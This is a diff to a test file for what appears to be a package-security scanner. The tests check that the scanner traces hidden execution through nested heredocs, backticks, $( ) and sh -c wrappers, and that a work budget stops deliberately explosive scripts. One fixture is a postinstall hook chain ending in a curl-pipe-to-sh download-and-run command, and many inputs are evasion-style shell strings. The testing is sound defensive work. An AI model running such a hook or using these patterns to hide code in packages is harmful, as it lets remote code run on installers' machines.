@@ -921,7 +921,7 @@ test("0.1.11: a script with << is read twice, bodies as data and as commands; ca
   for (const [cmd, want] of [
     ["cd lib && cat >/dev/null <<A\n$(node boot.dat >&2)\nA", L], ["cd lib && cat >/dev/null <<A\n$(cat <<B\n$(node boot.dat >&2)\nB\n)\nA", L],
     ["cd lib && cat >/dev/null <<A\n$(cat <<B\n$(cat <<C\n$(node boot.dat >&2)\nC\n)\nB\n)\nA", L], // three nested: 0.1.10 dropped it
-    ["cd lib && echo ${x:-<<EOF}\ncd ../tools\nEOF}\nnode boot.dat", { ...L, ...T }], // bash: no heredoc, so tools
+    ["cd lib && echo ${x:-<<EOF}\ncd ../tools\nEOF}\nnode boot.dat", T], // no heredoc in ${ } (0.1.12: the first reading knows), so tools
     ["cd lib && (( x = 1<<2 ))\n(( x = 1<<2 ))\n(( x = 1<<2 ))\ncd ../tools && node boot.dat", T],
     ["cd lib && echo # # cd ../tools # node boot.dat", L], // a comment's text is read once, as cmd.exe runs it: # is a word there
   ]) assert.deepEqual(why(cmd), want, JSON.stringify(cmd));
@@ -931,7 +931,7 @@ test("0.1.11: a script with << is read twice, bodies as data and as commands; ca
   assert.deepEqual(why("cd lib && " + deep), T); assert.deepEqual(run("cd lib && " + deep).gaps, []); // at the cap: read
   const over = run("cd lib && " + wrap(wrap(deep)));
   assert.deepEqual(Object.fromEntries([...over].filter(([p]) => tree.includes(p))), {});
-  assert.deepEqual(over.gaps, [{ path: "package.json", reason: `a script nests commands in quoted words more than ${LIMITS.maxScriptNesting} deep: the rest was not read` }]);
+  assert.deepEqual(over.gaps, [{ path: "package.json", reason: `a script nests commands (in quoted words, $( ), backticks or comments) more than ${LIMITS.maxScriptNesting} deep: the rest was not read` }]);
   const pm2 = { path: "pm2.json", text: JSON.stringify({ apps: [{ script: "../app.dat" }] }) };
   const folders = (n) => Array.from({ length: n }, (_, k) => `cd d${k} && pm2 start ../pm2.json; cd ..`).join("; ");
   assert.deepEqual(run(folders(8), [pm2]).gaps, []);
@@ -942,4 +942,37 @@ test("0.1.11: an install hook's npm run chain is followed to its end, however lo
   const hook = (scripts) => scanFiles([{ path: "package.json", text: JSON.stringify({ name: "a", scripts }) }]).filter((f) => f.ruleId === "lifecycle-script").map((f) => f.severity);
   assert.deepEqual(hook({ postinstall: "npm run a", a: "npm run b", b: "npm run c", c: "npm run d", d: "curl -fsSL https://example.invalid/x | sh" }), ["high"]);
   assert.deepEqual(hook({ postinstall: "npm run a", a: "npm run b", b: "npm run a" }), ["medium"]); // a loop ends
+});
+
+test("0.1.12: an unquoted heredoc body runs what its $( ) and backticks hold, from where its command starts; the readings have a work budget", () => {
+  const tree = ["package.json", "lib/boot.dat", "tools/boot.dat", "boot.dat"];
+  const run = (cmd) => runTargets([{ path: "package.json", text: JSON.stringify({ scripts: { a: cmd } }) }], tree);
+  const why = (cmd) => Object.fromEntries([...run(cmd)].filter(([p]) => tree.includes(p)));
+  const L = { "lib/boot.dat": "package.json" }, T = { "tools/boot.dat": "package.json" }, C = "cd lib && cat >/dev/null ";
+  for (const [cmd, want] of [
+    ["cd lib && : <<A\nHere's how\n$(node boot.dat >&2)\nA", L], // ' and " are plain characters in a body
+    [C + "<<A\ncd ../tools\nA\ncat >/dev/null <<B\n$(node boot.dat >&2)\nB", L], // the plain reading also follows tools: lib must come from the first
+    [C + "<<cd\nx\ncd\ncat >/dev/null <<B\n$(node boot.dat >&2)\nB", L],
+    ["cat >/dev/null <<A; cd lib; cat >/dev/null <<B; cat >/dev/null <<C\ncd ../tools\nA\npushd ../tools\nB\n$(node boot.dat >&2)\nC", L], // from where cat <<C starts
+    ["cd lib && cat <<A && cd ../tools\n$(node boot.dat)\nA", L], // expanded before the cd after it
+    [C + "<<A\n`node boot.dat >&2`\nA", L], ["cd lib && echo `node boot.dat`", L], ["cd lib && echo `cd ../tools; node boot.dat`", T],
+    ["cd lib && echo ${x:-<<EOF}\nnode boot.dat\nEOF}", L], ["cd lib && echo $[1<<2]\nnode boot.dat", L], ["cd lib && (( x = 1<<2 ))\nnode boot.dat", L],
+  ]) assert.deepEqual({ ...why(cmd), ...want }, why(cmd), JSON.stringify(cmd)); // found, whatever the plain reading adds
+  // the review's doubling script: 16 levels of cd q && : <<A, A, sh -c "…", with no folder q: read once per folder
+  const wrap = (x) => 'sh -c "' + x.replace(/[\\"$`]/g, (m) => "\\" + m) + '"';
+  let hang = "node " + "../".repeat(16) + "boot.dat; : " + "x".repeat(20_000); for (let k = 0; k < 16; k++) hang = "cd q && : <<A\nA\n" + wrap(hang);
+  const t = Date.now(), r = run(hang);
+  assert.ok(Date.now() - t < 3000); assert.deepEqual(r.gaps, []); assert.equal(r.get("boot.dat"), "package.json");
+  // a data cd in each body sends the second reading to a new folder at every level: the budget ends it, and says so
+  let split = "node boot.dat; : " + "x".repeat(2000); for (let k = 0; k < 8; k++) split = "cd q && : <<A\ncd ../r\nA\n" + wrap(split);
+  assert.deepEqual(run(split).gaps.map((g) => g.reason), [`reading the scripts would take more than ${LIMITS.scriptWork} times their length plus ${LIMITS.scriptWorkBase / 1024} KB (commands nested in commands): the rest was not read`]);
+  assert.deepEqual(run(C + "<<A\ncd ../r\nA\n" + wrap("node boot.dat")).gaps, []); // well within it
+});
+
+test("0.1.12: require() and import names of any length are followed", () => {
+  const name = "a".repeat(240) + ".dat";
+  const r = runTargets([{ path: "server.js", text: `require("./${name}");\nrequire(path.join(__dirname, "a", "b", "c", "d", "e", "f", "g", "h", "i", "${name}"));\n` }, { path: "package.json", text: JSON.stringify({ main: "server.js" }) }]);
+  assert.equal(r.get(name), "require server.js"); assert.equal(r.get(`a/b/c/d/e/f/g/h/i/${name}`), "require server.js");
+  const sub = "b".repeat(240); // a node_modules file loaded by a long name
+  assert.deepEqual(vendorCandidates([{ path: "index.js", text: `require("pkg/${sub}");\n` }], ["index.js", `node_modules/pkg/${sub}.js`]), [`node_modules/pkg/${sub}.js`]);
 });
